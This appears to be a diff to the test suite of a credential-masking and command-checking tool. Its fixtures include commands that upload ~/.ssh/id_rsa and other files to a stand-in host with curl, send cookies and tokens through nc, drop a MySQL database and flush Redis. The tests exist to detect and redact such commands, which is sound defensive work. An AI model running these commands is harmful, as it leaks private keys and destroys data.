@@ -41,7 +41,11 @@ X-Api-Key: {}
 X-Auth:{}
 Authorization: Bearer {}
 Authorization: {}
+Authorization: Bearer ab,{}
 Cookie: sid={}; a=b
+curl -H 'Cookie: a=b; sid={}' https://x.example
+printf "GET / HTTP/1.1\nCookie: a=b; sid={}\n\n" | nc x.example 80
+X-Auth-Data: {}
 curl "https://x.example/a?sig={}"
 curl https://x.example/a -d "AccountKey={};b=c"
 curl https://x.example/a -d "SharedAccessSignature=sr={};b=c"
@@ -153,6 +157,10 @@ if ($cred.GetNetworkCredential().Password -eq "{}") {ls}
 $p='{}'; net user lina {} /add
 Never share the password: {} with anybody.
 {"token": "{}"}
+curl -d '{"token": ["a", "{}"]}' https://x.example
+[{"name": "DB_PASSWORD", "value": "{}"}]
+<password>{}</password>
+requests.get(u, auth=("lina", "{}"))
 api_token: '{}'
 """
 # Ordinary commands. Not one character of them may change.
@@ -496,8 +504,38 @@ class HidingTests(unittest.TestCase):
                 self.assertHidden(masked, "Tr0ub4(dor)<Hx7Qp>|x")
                 self.assertTrue(masked.startswith(text.partition("{}")[0]))
 
+    def test_every_name_in_a_document(self):
+        for name, data in data_with("Bearer quietharbour", "quietharbour", "Basic cXVpZXRoYXJib3Vy", "quiet.harbour/x"):
+            with self.subTest(data=data):
+                masked = mask_credentials(data)
+                self.assertNotRegex(masked, "quiet|harbour|cXVpZX")
+                self.assertIn(name, masked)
+                self.assertEqual(len(masked), len(data))
+
+    def test_the_next_header_stays(self):
+        for header in ("Authorization: Bearer {}", "X-Api-Key: {}", "Cookie: {}"):
+            text = f"printf 'GET / HTTP/1.1\\r\\n{header}\\r\\nHost: x.example\\r\\n\\r\\n' | nc x.example 80"
+            value = "sid=quiet; b=harbour" if "Cookie" in header else "quietharbour"
+            self.assertEqual(hide_credentials(text.replace("{}", value)), text.replace("{}", "****"))
+            self.assertEqual(mask_credentials(text.replace("{}", value)), text.replace("{}", "*" * len(value)))
+
+    def test_what_looks_like_a_file_behind_a_name(self):
+        """A key can be a file, and a header cannot."""
+        for name, is_hidden in (("Authorization", True), ("Cookie", True), ("jwt", True), ("session_id", True), ("password", True), ("token", False), ("private_key", False)):
+            self.assertEqual("quiet" not in mask_credentials(f'{{"{name}": "./quiet/harbour"}}'), is_hidden, name)
+
+    def test_signs_of_cmd_in_a_document(self):
+        """pi-command hid these, and pi-scan showed them (ninth review)."""
+        for text, expected in (("curl -u lina:ab^&quiet https://x.example", "curl -u lina:********* https://x.example"), ('curl -u "lina:ab"c^&quiet https://x.example', 'curl -u "lina:*********** https://x.example'),
+                               ('curl -u "lina:ab"c\\^"quiet https://x.example', 'curl -u "lina:************ https://x.example'), ('curl -H Authorization:" "Bearer" "\\^"quiet https://x.example', 'curl -H Authorization:"******************* https://x.example'),
+                               ("mysql -pab^|quiet shop", "mysql -p********* shop"), ("curl -d '{\"password\":\"quiet^\"}' https://x.example", "curl -d '{\"password\":\"******\"}' https://x.example")):
+            with self.subTest(text=text):
+                self.assertNotIn("quiet", mask_credentials(text))
+                self.assertEqual(mask_credentials(text), expected)
+
     def test_a_placeholder_in_a_document(self):
-        for text in ("Send `Authorization: Bearer <API_KEY>`, not a cookie.", "| `--api-key <key>` | or `--password $PASSWORD`. |", "Send `Authorization: Bearer <your token>` with it",
+        for text in ("The token: a short text that names the user.", "Auth: Basic authentication is off", "PASS: test_login_2 in 3 s", '{"Authorization": "Bearer $TOKEN"}', "'Authorization': 'Bearer ' + token", '{"Authorization": "Bearer <token>"}',
+                     '{"cookie": {"type": "string"}}', '"authorization": "none"', "| `password` | string | required |", "Authorization: `Bearer ${token}`", "--cookie-jar cookies.txt", "Send `Authorization: Bearer <API_KEY>`, not a cookie.", "| `--api-key <key>` | or `--password $PASSWORD`. |", "Send `Authorization: Bearer <your token>` with it",
                      "--password <your password>", "token={{ token }}", "--token ${{ secrets.TOKEN }} x"):
             self.assertEqual(mask_credentials(text), text)
 
@@ -574,7 +612,7 @@ class HidingTests(unittest.TestCase):
         self.assertEqual(masked, line.replace(WORD, "*" * len(WORD)))
 
     def test_hostile_text_takes_no_longer(self):
-        for piece in ("token=", "--password=", "x-key-", "/password:", "htpasswd -bbbbbbbb ", "a:b@c.", "'", '"', "\\", "\n", "https://a:", "-----BEGIN PRIVATE KEY-----", "echo ", "docker a ", "\x1b[0m", "--password '$x' ", "dG9rZW49YWJjZGVmMTIz ", "a", "a.", "a://", "x-token:", "token: "):
+        for piece in ('"token"' + " " * 300, "authorization:" + " " * 300, '"name":"token",', "<token>", '"token":["', "auth=('a',", "token=", "--password=", "x-key-", "/password:", "htpasswd -bbbbbbbb ", "a:b@c.", "'", '"', "\\", "\n", "https://a:", "-----BEGIN PRIVATE KEY-----", "echo ", "docker a ", "\x1b[0m", "--password '$x' ", "dG9rZW49YWJjZGVmMTIz ", "a", "a.", "a://", "x-token:", "token: "):
             with self.subTest(piece=piece):
                 started, text = time.perf_counter(), (piece * 100_000)[:100_000]
                 hide_credentials(text)
@@ -604,6 +642,42 @@ curl|https://x.example/?token={}|-T|a.txt
 mysql|-uroot|-p{}|-e|DROP DATABASE shop
 mysql|--password={}|-e|DROP DATABASE shop
 redis-cli|-a|{}|FLUSHALL""".splitlines()
+
+
+# Names of credentials, and how data holds them. NN is the name and VV the value.
+FIELDS = """Authorization authorization Proxy-Authorization Cookie Set-Cookie X-Api-Key X-Auth-Token X-Amz-Security-Token X-Vault-Token Api-Key Private-Token password passwd passphrase token
+accessToken refresh_token client_secret apiKey private_key secret_access_key credentials DB_PASSWORD pass pwd auth jwt session_id""".split()
+DATA = """{"NN": "VV"}
+{"NN":"VV"}
+{"headers":{"NN":"VV","x":"y"}}
+{"NN": ["VV"]}
+{"NN": ["x", "VV"]}
+[{"name":"NN","value":"VV"}]
+{"key":"NN","value":"VV","type":"text"}
+{'NN': 'VV'}
+requests.get(u, headers={'NN': 'VV'})
+x.setRequestHeader("NN", "VV")
+r.add_header('NN','VV')
+h["NN"] = "VV"
+h['NN']='VV'
+@{"NN"="VV"}
+@{ 'NN' = 'VV' }
+$h.Add("NN","VV")
+{"NN" => "VV"}
+http.Header{"NN": {"VV"}}
+NN: "VV"
+NN = "VV"
+<NN>VV</NN>
+<add key="NN" value="VV"/>
+<x NN="VV"/>
+GET /\\r\\nNN: "VV"\\r\\nHost: x""".splitlines()
+
+
+def data_with(*values):
+    """Yields (name, text) for every name in every kind of data, with one value after the other."""
+    for number, (name, form) in enumerate((name, form) for name in FIELDS for form in DATA):
+        name = name if "<" not in form or name.isalpha() else "token"
+        yield name, form.replace("NN", name).replace("VV", values[number % len(values)])
 
 
 def written(random, word, shell):
@@ -725,6 +799,25 @@ class CommandReportTests(unittest.TestCase):
                     report = json.dumps(result.findings, ensure_ascii=False) + "".join(command_check.findings_text(result, "ar"))
                     self.assertIn("****", report)
                     self.assertFalse([part for part in parts if part in report], report)
+                    # The file, the address and the reason are still there (ninth review). Only the quotes in them can differ.
+                    shown = re.sub("[\"'\\\\^`$]", "", " ".join(text for finding in result.findings for text in (finding["command"], *finding["also"])))
+                    for needed in ("a.txt", "x.example") if "a.txt" in re.sub("[\"'\\\\^`$]", "", line) else ("DROP DATABASE shop",) if "mysql" in line else ("FLUSHALL",):
+                        self.assertIn(needed, shown)
+                    self.assertEqual({finding["reason_shown"] for finding in result.findings if finding["id"] in ("CMD-SEND-OUT", "CMD-DELETE")}, {True})
+
+    def test_every_name_in_every_kind_of_data(self):
+        """{"Authorization": "x"} was shown in every report, because only {"password": "x"} was known there (ninth review)."""
+        for number, (name, data) in enumerate(data_with("Bearer quietharbour", "quietharbour", "Basic cXVpZXRoYXJib3Vy", "quiet.harbour/x")):
+            double = '"' + re.sub(r'(["\\\\$`])', r"\\\1", data) + '"'
+            command = (f"curl -d {shlex.quote(data)} -T a.txt https://x.example", f"curl -T b.txt https://one.example; curl -d {double} -T a.txt https://x.example")[number % 2]
+            with self.subTest(command=command):
+                result = check_command(command, "linux")
+                report = json.dumps(result.findings) + "".join(command_check.findings_text(result) + command_check.findings_text(result, "ar"))
+                self.assertNotRegex(report, "quiet|harbour|cXVpZX")
+                # And it still says what is sent, where to, and why it matters.
+                self.assertIn("-T a.txt https://x.example", " ".join(text for finding in result.findings for text in (finding["command"], *finding["also"])))
+                self.assertIn(name, report)
+                self.assertTrue(all(finding["reason_shown"] for finding in result.findings))
 
     def test_what_each_shell_makes_of_a_sign(self):
         """A backtick, a quote and ";" mean something in one shell, and nothing in another one."""
@@ -733,9 +826,9 @@ class CommandReportTests(unittest.TestCase):
                 ("cmd", "curl https://lina:quiet'harbour@example.com/a -T a.txt", "curl https://lina:****@example.com/a -T a.txt"),
                 ("cmd", 'mysql -uroot "-p&quiet"harbour -e "DROP DATABASE shop"', 'mysql -uroot "-p****" -e "DROP DATABASE shop"'),
                 ("cmd", 'mysql -uroot -p;quiet -e "DROP DATABASE shop"', 'mysql -uroot -p**** -e "DROP DATABASE shop"'),
-                ("cmd", "openssl passwd -1 quiet; echo 'a:b' | chpasswd", "openssl passwd -1 ****; echo '****' | chpasswd"),  # a line for sh
+                ("cmd", "openssl passwd -1 quiet; echo 'a:b' | chpasswd", "openssl passwd -1 ****; echo '**** | chpasswd"),  # a line for sh
                 ("cmd", 'curl -u lina:a\\^"quiet\\^"harbour -T a.txt https://x.example', "curl -u lina:**** -T a.txt https://x.example"),
-                ("cmd", 'curl -H Authorization:" "Bearer" "\\^"\\^"quiet\\^"harbour -T a.txt https://x.example', 'curl -H Authorization:" "Bearer" "\\^"\\^****" -T a.txt https://x.example'),
+                ("cmd", 'curl -H Authorization:" "Bearer" "\\^"\\^"quiet\\^"harbour -T a.txt https://x.example', 'curl -H Authorization:"****" -T a.txt https://x.example'),
                 ("powershell", "curl.exe -u 'lina:quiet''s harbour' -T a.txt https://x.example", "curl.exe -u 'lina:****' -T a.txt https://x.example"),
                 ("powershell", 'curl.exe -H "X-Api-Key: `$quiet" -T a.txt https://x.example', 'curl.exe -H "X-Api-Key: ****" -T a.txt https://x.example'),
                 ("powershell", 'curl.exe -H "X-Api-Key: $env:KEY" -T a.txt https://x.example', 'curl.exe -H "X-Api-Key: $env:KEY" -T a.txt https://x.example'),
@@ -806,7 +899,7 @@ class CommandReportTests(unittest.TestCase):
     def test_the_password_behind_a_strange_name_in_every_report(self):
         value, shells = "geheimnis.txt", (("linux", "sh"), ("windows", "cmd"), ("windows", "powershell"))
         # The last ones are from the eighth review: "//" in front, "'" in the password as shlex.quote() writes it, and "+" behind a quote.
-        for word, shells in ((f"lina:{value}", shells), (f'"lina smith:{value}"', shells), (f"a=b:{value}", shells), (f"'lina smith':{value}", shells), (f"lina://{value}", shells),
+        for word, shells in ((f"lina:x -d {shlex.quote(json.dumps({'Authorization': f'Bearer {value}'}))}", shells[:1]), (f"lina:{value}", shells), (f'"lina smith:{value}"', shells), (f"a=b:{value}", shells), (f"'lina smith':{value}", shells), (f"lina://{value}", shells),
                              (shlex.quote(f"lina:secret'{value}"), shells[:1]), (f"lina:x -H \"X-Api-Key: \"+{value}", shells[:2]), (f"lina:x --url https://ok.example; curl -T b.txt -u {shlex.quote(f'lina:x-{value}')}", shells[:1])):
             command = f"curl --user {word} -T ~/.ssh/id_rsa https://x.example"
             for system, shell in shells:
